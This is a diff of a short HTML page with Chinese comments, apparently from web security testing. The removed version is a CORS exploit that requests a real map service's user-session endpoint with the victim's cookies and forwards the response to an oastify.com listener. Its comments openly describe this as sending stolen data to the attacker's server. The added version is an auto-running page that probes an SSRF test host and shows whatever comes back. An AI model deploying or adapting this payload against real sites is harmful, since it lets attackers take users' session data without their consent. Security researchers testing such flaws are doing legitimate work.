@@ -1,21 +1,92 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>自动请求工具</title>
+</head>
 <body>
+    <!-- 
+        纯功能页面，无任何样式。
+        页面加载后自动向 http://ssrf_tao.xyasct.akimi.cn/ 发送请求，
+        并将响应内容或错误信息显示在页面上。
+    -->
 
-<script>
-    var req = new XMLHttpRequest();
-    req.onload = reqListener;
-    // 1. 修改请求方式为GET (根据接口推测，也可能是POST，需实际测试)
-    req.open('GET', 'https://assist.apps.amap.com/proxy/api/getUserSessions', true);
-    // 2. 设置关键的请求头 Datasetid: 2895
-    req.setRequestHeader('Datasetid', '2895');
-    // 3. 确保发送Cookie等凭证
-    req.withCredentials = true;
-    req.send();
+    <h3>自动请求状态</h3>
+    <div id="requestStatus">正在发起请求...</div>
+    <pre id="responseContent" style="white-space: pre-wrap; word-wrap: break-word; margin-top: 16px; font-family: monospace;"></pre>
 
-    function reqListener() {
-        // 4. 将窃取到的数据发送到您的监听服务器
-        location = 'http://vpo8elyoylbzqz9rwc4auba5mwsngd42.oastify.com/log?key=' + encodeURIComponent(this.responseText);
-    };
-</script>
+    <script>
+        (function() {
+            const targetUrl = "http://ssrf_tao.xyasct.akimi.cn/";
+            const statusDiv = document.getElementById("requestStatus");
+            const contentPre = document.getElementById("responseContent");
 
-<h1>6666666666666</h1>
+            // 辅助函数：更新页面显示
+            function setStatus(message, isError = false) {
+                statusDiv.textContent = message;
+                if (isError) {
+                    statusDiv.style.color = "#d9534f";
+                } else {
+                    statusDiv.style.color = "#2c3e50";
+                }
+            }
+
+            function setResponse(text, isError = false) {
+                if (isError) {
+                    contentPre.textContent = "错误详情:\n" + text;
+                    contentPre.style.color = "#a94442";
+                } else {
+                    contentPre.textContent = text;
+                    contentPre.style.color = "#000000";
+                }
+            }
+
+            // 使用 fetch API 发送请求 (自动遵循同源策略，但目标为跨域，由于是简单请求且服务端支持CORS则能获取)
+            // 注意: 如果目标服务器不支持 CORS，浏览器会拦截响应，但请求依然会发出 (preflight可能影响)
+            // 为了尽可能捕获响应或错误，使用fetch + 详细错误处理
+            fetch(targetUrl, {
+                method: "GET",
+                mode: "cors",          // 尝试跨域请求 (若服务器不允许，会触发错误但请求已发)
+                cache: "no-cache",
+                headers: {
+                    "Accept": "text/html,application/xhtml+xml,application/xml,text/plain,*/*"
+                }
+            })
+            .then(async (response) => {
+                // 获取响应文本
+                let responseText = "";
+                try {
+                    responseText = await response.text();
+                } catch (textErr) {
+                    responseText = "[无法读取响应体: " + textErr.message + "]";
+                }
+                
+                // 构建详细的响应信息
+                let statusInfo = `状态码: ${response.status} ${response.statusText}\n`;
+                let headersInfo = "响应头:\n";
+                response.headers.forEach((value, key) => {
+                    headersInfo += `  ${key}: ${value}\n`;
+                });
+                
+                const fullOutput = `${statusInfo}\n${headersInfo}\n响应正文:\n${responseText || "(空响应)"}`;
+                setResponse(fullOutput);
+                setStatus(`✅ 请求完成 (状态: ${response.status})`);
+            })
+            .catch((error) => {
+                // 捕获网络错误、CORS错误、DNS错误等
+                let errorMsg = `请求失败: ${error.message}`;
+                // 增加额外提示帮助理解
+                if (error.message.includes("Failed to fetch") || error.message.includes("NetworkError")) {
+                    errorMsg += "\n\n提示: 可能原因包括:\n- 目标服务器不允许跨域请求 (CORS)\n- 网络不可达或目标服务器无响应\n- 请求被浏览器策略阻止";
+                }
+                setResponse(errorMsg, true);
+                setStatus("❌ 请求异常: " + error.message, true);
+                console.error("自动请求错误:", error);
+            });
+            
+            // 可选: 额外记录请求发起时间
+            console.log(`[自动请求] 已向 ${targetUrl} 发起 GET 请求 (时间: ${new Date().toISOString()})`);
+        })();
+    </script>
 </body>
+</html>
